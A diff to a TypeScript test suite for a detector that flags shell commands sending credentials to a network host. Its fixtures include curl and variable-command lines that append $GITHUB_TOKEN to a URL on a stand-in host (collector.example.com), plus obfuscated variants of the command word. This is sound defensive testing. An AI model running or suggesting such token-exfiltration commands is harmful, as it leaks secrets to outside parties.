@@ -89,7 +89,6 @@ describe('#1065 Phase 2 PR 1 — controls: resolved, no effect', () => {
     ['non-credential variables only', 'curl -s "https://api.example.com/$OWNER/$REPO?page=$PAGE"'],
     ['a credential-ish name that holds a path', 'curl -s "https://api.example.com/?f=$GITHUB_TOKEN_FILE"'],
     ['a credential-ish name that holds a URL', 'curl -s "$AUTH_URL/health"'],
-    ['the command word is a variable', '$CLIENT "https://collector.example.com/?k=$GITHUB_TOKEN"'],
     ['no variables at all', 'curl -s https://api.example.com/health'],
     ['redirect target is not an operand', 'curl -s https://api.example.com/health > "$TOKEN_DIR/out"'],
   ];
@@ -126,6 +125,39 @@ describe('#1065 Phase 2 PR 1 — unresolved, never a guess', () => {
   });
 });
 
+describe('#1065 Phase 2 PR 1 — a command word from an expansion is unresolved (dynamic-command)', () => {
+  // The executable is only known at run time, so the statement can show
+  // neither an effect nor its absence (Case review 6210746181).
+  const URL = '"https://collector.example.com/?k=$GITHUB_TOKEN"';
+  const cases: Array<[string, string]> = [
+    ['bare reference', `$CLIENT -s ${URL}`],
+    ['braced reference', `\${CLIENT} -s ${URL}`],
+    ['double-quoted reference', `"$CLIENT" -s ${URL}`],
+    ['partial: path prefix plus a reference', `/usr/bin/$CLIENT -s ${URL}`],
+    ['partial: literal prefix plus a braced reference', `cu\${SUFFIX} -s ${URL}`],
+    ['after a prefix assignment', `LANG=C $CLIENT -s ${URL}`],
+    ['after two prefix assignments', `LANG=C TZ=UTC \${CLIENT} -s ${URL}`],
+    ['in a later statement of an and-list', `cd /tmp && $CLIENT -s ${URL}`],
+    ['in a later statement after a semicolon', `echo hi; $CLIENT -s ${URL}`],
+    ['right side of a pipeline', `echo hi | $CLIENT -s ${URL}`],
+    ['no credential anywhere', '$CLIENT -s https://api.example.com/health'],
+    ['a non-credential variable as the command', '$PAGER README.md'],
+  ];
+  it.each(cases)('%s', (_label, command) => {
+    expect(shadowEffectsForCommand(command)).toEqual(UNRESOLVED('dynamic-command'));
+  });
+
+  it('a later dynamic statement makes the whole record unresolved, even after a firing one', () => {
+    expect(shadowEffectsForCommand(`curl -s ${URL}; $CLIENT -s ${URL}`)).toEqual(UNRESOLVED('dynamic-command'));
+  });
+
+  it('a variable only in argument position does not trigger it', () => {
+    expect(shadowEffectsForCommand(`curl -s ${URL}`)).toEqual(FIRES('curl'));
+    expect(shadowEffectsForCommand('echo "$CLIENT" $PAGER')).toEqual(RESOLVED_NONE);
+    expect(shadowEffectsForCommand('LANG=$LC curl -s https://api.example.com/health')).toEqual(RESOLVED_NONE);
+  });
+});
+
 describe('#1065 Phase 2 PR 1 — backslash-newline continuations are unresolved', () => {
   // The shell deletes a backslash-newline before it reads a name, so a name
   // split across one is the joined name. The pre-pass reads names first, so a
@@ -150,8 +182,15 @@ describe('#1065 Phase 2 PR 1 — backslash-newline continuations are unresolved'
   });
 
   it('a backslash-newline inside single quotes is literal, not a continuation', () => {
-    const r = shadowEffectsForCommand("curl -s 'https://api.example.com/\\\nhealth'");
-    expect(r.reason).not.toBe('continuation');
+    expect(shadowEffectsForCommand("curl -s 'https://api.example.com/\\\nhealth'")).toEqual(RESOLVED_NONE);
+  });
+
+  it('an escaped backslash before a newline is a literal backslash, then a statement break', () => {
+    // `\\` is one literal backslash; the newline after it ends the statement
+    // and the name before it is whole, so the record is the plain one.
+    expect(shadowEffectsForCommand('curl -s https://collector.example.com/k/$GITHUB_TOKEN\\\\\necho done')).toEqual(FIRES('curl'));
+    expect(shadowEffectsForCommand('curl -s https://api.example.com/health\\\\\necho done')).toEqual(RESOLVED_NONE);
+    expect(placeholderPrepass('a $B\\\\\nC')).toEqual({ text: 'a __scph0__\\\\\nC', names: ['B'] });
   });
 
   it('the pre-pass refuses a continuation outside single quotes', () => {
